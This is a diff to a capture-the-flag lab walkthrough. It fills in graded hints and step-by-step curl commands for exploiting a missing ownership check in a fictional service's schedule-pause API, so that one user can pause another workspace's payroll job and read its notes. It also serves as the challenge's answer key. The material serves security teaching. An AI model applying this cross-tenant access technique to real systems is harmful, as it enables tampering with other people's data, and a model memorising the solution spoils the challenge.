@@ -7,13 +7,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (20 points in CTFd)"
-    A route with two ids sometimes checks only one.
+    The **Status page** (`/api/v1/status`) lists every schedule with its id, HR's `payroll` too. Marketing may pause the schedules of its own pipelines; read that pause route in `services/api/app/routes/schedules.py`.
 
 ??? tip "Hint 2 (50 points in CTFd)"
-    Read the pause route.
+    The pause route's `_set_status` checks the workspace and the pipeline in the URL, then loads the schedule by its id alone. Nothing checks that the schedule belongs to that pipeline.
 
 ??? tip "Hint 3 (100 points in CTFd)"
-    Put your own pipeline in the path and HR's schedule after it.
+    Sign in as Mila through `POST /api/v1/auth/login`, then POST to `/api/v1/workspaces/marketing/pipelines/<one of Marketing's pipelines>/schedules/<payroll's schedule id>/pause`. The answer shows the schedule's notes; resume it afterwards.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F6</dd>
@@ -72,6 +72,8 @@ def run_schedule_now(ws: str, pipeline_id: str, schedule_id: str, p: Principal =
 
 ## Normal behaviour
 
+### Find the payroll schedule
+
 The public status page lists every schedule, with its id, so customers can see what is running:
 
 ```bash
@@ -84,14 +86,26 @@ curl -s "$PIPELYN/api/v1/status" | jq -c '.schedules[]'
 {"id":"sch_884500f0e040","pipeline":"campaign-weekly","workspace":"marketing","cron":"0 6 * * 1","status":"active","last_run":"2026-12-16T06:00:00Z"}
 ```
 
-Sign in as Mila (see [Welcome](00-welcome.md)):
+### Sign in as Mila
+
+Take Mila's password from her notes ([Welcome](00-welcome.md)) and trade it for a session token.
+The next commands send that token along:
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
 MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
 MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
   -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+echo "token: ${MILA:0:16}..."
 ```
+
+```text
+token: eyJhbGciOiJIUzI1...
+```
+
+If it says `null`, the password did not arrive: run the commands in the lab's folder.
+
+### Try to pause it through HR
 
 Mila has no access to HR, and pausing through HR is refused:
 
@@ -103,6 +117,8 @@ curl -s -X POST "$PIPELYN/api/v1/workspaces/hr/pipelines/x/schedules/$SCHED/paus
 ```text
 {"detail":"not a member of this workspace"}
 ```
+
+### Try to run it through her own pipeline
 
 Mila is a Builder in Marketing, so she may pause Marketing's schedules. "Run now" through her own
 pipeline does not find the payroll schedule:
@@ -119,7 +135,9 @@ curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$
 
 ## Exploit
 
-Pause through her own pipeline instead:
+### Pause it through her own pipeline
+
+The pause route does not make that check. Send the same schedule id to it:
 
 ```bash
 curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$SCHED/pause" \
@@ -139,7 +157,11 @@ curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$
 ```
 
 Payroll is paused, and the response carries the schedule's notes, which the status page leaves
-out. The status page now shows it too:
+out. The change reference in them is the flag.
+
+### Check the status page
+
+See that it really happened, on the page customers read:
 
 ```bash
 curl -s "$PIPELYN/api/v1/status" | jq -r '.schedules[] | select(.pipeline == "payroll") | .status'
@@ -149,7 +171,9 @@ curl -s "$PIPELYN/api/v1/status" | jq -r '.schedules[] | select(.pipeline == "pa
 paused
 ```
 
-Put it back, the way a careful tester would:
+### Put it back
+
+Resume the schedule, the way a careful tester would:
 
 ```bash
 curl -s -X POST "$PIPELYN/api/v1/workspaces/marketing/pipelines/$OWN/schedules/$SCHED/resume" \
